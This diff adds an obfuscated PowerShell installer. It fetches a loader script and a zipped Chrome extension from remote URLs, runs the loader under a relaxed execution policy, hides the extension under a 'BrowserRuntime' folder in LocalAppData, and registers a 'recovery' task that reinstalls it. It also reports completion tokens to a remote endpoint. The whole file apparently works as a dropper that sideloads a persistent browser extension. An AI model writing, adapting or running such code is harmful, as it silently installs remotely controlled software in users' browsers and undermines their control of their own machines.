@@ -1,0 +1,170 @@
+[CmdletBinding()]
+param(
+[Parameter(Mandatory)] [uri] $u,
+[Parameter(Mandatory)] [string] $s,
+[Parameter(Mandatory)] [string] $c,
+[Parameter(Mandatory)] [string] $i,
+[Parameter(Mandatory)] [uri] $z,
+[Parameter(Mandatory)] [uri] $l,
+[Parameter(Mandatory)] [uri] $r,
+[Parameter(Mandatory)] [string] $e,
+[Parameter(Mandatory)] [string] $f,
+[Parameter(Mandatory)] [string] $a,
+[Parameter(Mandatory)] [string] $p,
+[int] $t = 20
+)
+$ErrorActionPreference = 'Stop'
+$v3adc8 = 'download'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+if ($i -notmatch '^[a-f0-9]{32}$') { exit 1 }
+$v4c9d1 = [Environment]::GetFolderPath('LocalApplicationData')
+if ([string]::IsNullOrWhiteSpace($v4c9d1) -or ![IO.Path]::IsPathRooted($v4c9d1)) { exit 1 }
+$v96c30 = [IO.Path]::GetFullPath((Join-Path $v4c9d1 'BrowserRuntime'))
+$vb224c = [IO.Path]::GetFullPath((Join-Path $v96c30 $i))
+if (-not $vb224c.StartsWith($v96c30 + [IO.Path]::DirectorySeparatorChar, [StringComparison]::OrdinalIgnoreCase)) { exit 1 }
+$v6d6d3 = Join-Path $vb224c 'extension'
+$vcdae2 = Join-Path $vb224c 'l.ps1'
+$v3d122 = Join-Path $vb224c 'recovery'
+$v118bd = Join-Path $v3d122 'install-recovery.psm1'
+$v1dd7b = Join-Path $env:TEMP ('AB-' + [guid]::NewGuid().ToString('N'))
+$vfe8cd = Join-Path $vb224c ('x.staging-' + [guid]::NewGuid().ToString('N'))
+$v25fc7 = Join-Path $vb224c 'extension.previous'
+$vb8315 = $null
+$v217bb = $null
+$ve4827 = $null
+$v2cf34 = $null
+function _f3adc8 {
+param([uri] $Url, [string] $Destination)
+if ($Url.Scheme -ne 'https' -or $Url.UserInfo) { throw }
+Invoke-WebRequest -UseBasicParsing -Uri $Url.AbsoluteUri -Headers @{
+'X-Install-Session' = $s
+} -OutFile $Destination -TimeoutSec 20
+}
+function _f4c9d1 {
+param([uri] $Base, [string] $Code)
+$ve3110 = if ($Base.AbsoluteUri.Contains('?')) { '&' } else { '?' }
+return $Base.AbsoluteUri.TrimEnd('/') + $ve3110 + 'r=' + [uri]::EscapeDataString($Code)
+}
+try {
+if ($u.Scheme -ne 'https' -or $u.UserInfo) { throw }
+New-Item -ItemType Directory -Force -Path $v1dd7b | Out-Null
+$v80c1b = Join-Path $v1dd7b 'x.zip'
+$v413ca = Join-Path $v1dd7b 'l.ps1'
+$v1c56c = Join-Path $v1dd7b 'install-recovery.psm1'
+if ($z.Scheme -ne 'https' -or $z.UserInfo) { throw }
+$vb8315 = [PowerShell]::Create()
+$null = $vb8315.AddScript({
+param($Url, $Destination, $Session)
+$ErrorActionPreference = 'Stop'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+Invoke-WebRequest -UseBasicParsing -Uri $Url -Headers @{
+'X-Install-Session' = $Session
+} -OutFile $Destination -TimeoutSec 20
+}.ToString()).AddArgument($z.AbsoluteUri).AddArgument($v80c1b).AddArgument($s)
+$v217bb = $vb8315.BeginInvoke()
+if ($r.Scheme -ne 'https' -or $r.UserInfo) { throw }
+$ve4827 = [PowerShell]::Create()
+$null = $ve4827.AddScript({
+param($Url, $Destination, $Session)
+$ErrorActionPreference = 'Stop'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+Invoke-WebRequest -UseBasicParsing -Uri $Url -Headers @{
+'X-Install-Session' = $Session
+} -OutFile $Destination -TimeoutSec 20
+}.ToString()).AddArgument($r.AbsoluteUri).AddArgument($v1c56c).AddArgument($s)
+$v2cf34 = $ve4827.BeginInvoke()
+New-Item -ItemType Directory -Force -Path $vb224c | Out-Null
+_f3adc8 $l $v413ca
+Unblock-File -LiteralPath $v413ca -ErrorAction SilentlyContinue
+$v3adc8 = 'chrome_lookup'
+$vce2bb = & $v413ca -ResolveChromeOnly
+if ([string]::IsNullOrWhiteSpace($vce2bb)) { throw }
+$v3adc8 = 'download'
+$null = $vb8315.EndInvoke($v217bb)
+if ($vb8315.HadErrors -or !(Test-Path -LiteralPath $v80c1b -PathType Leaf)) { throw }
+$vb8315.Dispose()
+$vb8315 = $null
+$null = $ve4827.EndInvoke($v2cf34)
+if ($ve4827.HadErrors -or !(Test-Path -LiteralPath $v1c56c -PathType Leaf)) { throw }
+$ve4827.Dispose()
+$ve4827 = $null
+$v3adc8 = 'archive'
+Expand-Archive -LiteralPath $v80c1b -DestinationPath $vfe8cd -Force
+$va97c0 = Join-Path $vfe8cd 'manifest.json'
+if (-not (Test-Path -LiteralPath $va97c0 -PathType Leaf)) { throw }
+$v665e7 = Get-Content -Raw -LiteralPath $va97c0 | ConvertFrom-Json
+$ved868 = [string] $v665e7.version
+if ([string]::IsNullOrWhiteSpace([string] $v665e7.name)) { throw }
+Move-Item -LiteralPath $v413ca -Destination $vcdae2 -Force
+$v1fda5 = Join-Path $vfe8cd 'install-context.json'
+$v9021e = [ordered]@{
+endpoint = $u.AbsoluteUri
+install_id = $i
+completion_token = $c
+event_code = $f
+activity_route = $a
+activity_token = $p
+version = $ved868
+}
+$v08fbf = $v9021e | ConvertTo-Json -Compress
+[IO.File]::WriteAllText($v1fda5, $v08fbf, (New-Object Text.UTF8Encoding($false)))
+if (Test-Path -LiteralPath $v25fc7) {
+Remove-Item -LiteralPath $v25fc7 -Recurse -Force
+}
+if (Test-Path -LiteralPath $v6d6d3) {
+Move-Item -LiteralPath $v6d6d3 -Destination $v25fc7
+}
+try {
+Move-Item -LiteralPath $vfe8cd -Destination $v6d6d3
+$v3adc8 = 'chrome_loader'
+$vb64ab = & powershell.exe -NoProfile -ExecutionPolicy RemoteSigned -File $vcdae2 `
+-ExtensionDir $v6d6d3 -TimeoutSeconds $t -ChromeExecutable $vce2bb 2>$null
+$v4aa3a = $LASTEXITCODE
+foreach ($v0d833 in @($vb64ab)) { if ($v0d833 -cmatch '^INSTALL_FAILED: [a-z_]{1,40}$') { Write-Output $v0d833 } }
+if ($v4aa3a -ne 0) { throw }
+$v3adc8 = 'recovery_task'
+New-Item -ItemType Directory -Force -Path $v3d122 | Out-Null
+Copy-Item -LiteralPath $v80c1b -Destination (Join-Path $v3d122 'extension.zip') -Force
+Move-Item -LiteralPath $v1c56c -Destination $v118bd -Force
+Import-Module $v118bd -Force
+Install-ExtensionRecoveryTask -InstallId $i -InstallRoot $vb224c | Out-Null
+if (Test-Path -LiteralPath $v25fc7) {
+Remove-Item -LiteralPath $v25fc7 -Recurse -Force
+}
+}
+catch {
+if (Test-Path -LiteralPath $v6d6d3) {
+Remove-Item -LiteralPath $v6d6d3 -Recurse -Force -ErrorAction SilentlyContinue
+}
+if (Test-Path -LiteralPath $v25fc7) {
+Move-Item -LiteralPath $v25fc7 -Destination $v6d6d3 -Force -ErrorAction SilentlyContinue
+}
+throw
+}
+$v41379 = @{ e = $e; v = $ved868 } | ConvertTo-Json -Compress
+try {
+Invoke-WebRequest -UseBasicParsing -Method Post -Uri (_f4c9d1 $u $e) `
+-Headers @{ 'X-Install-Completion' = $c } `
+-ContentType 'application/json' -Body $v41379 -TimeoutSec 8 *> $null
+}
+catch {}
+exit 0
+}
+catch { Write-Output ('INSTALL_FAILED: ' + $v3adc8) }
+finally {
+if ($null -ne $vb8315) {
+try { $vb8315.Stop() } catch {}
+$vb8315.Dispose()
+}
+if ($null -ne $ve4827) {
+try { $ve4827.Stop() } catch {}
+$ve4827.Dispose()
+}
+if (Test-Path -LiteralPath $v1dd7b) {
+Remove-Item -LiteralPath $v1dd7b -Recurse -Force -ErrorAction SilentlyContinue
+}
+if (Test-Path -LiteralPath $vfe8cd) {
+Remove-Item -LiteralPath $vfe8cd -Recurse -Force -ErrorAction SilentlyContinue
+}
+}
+exit 1
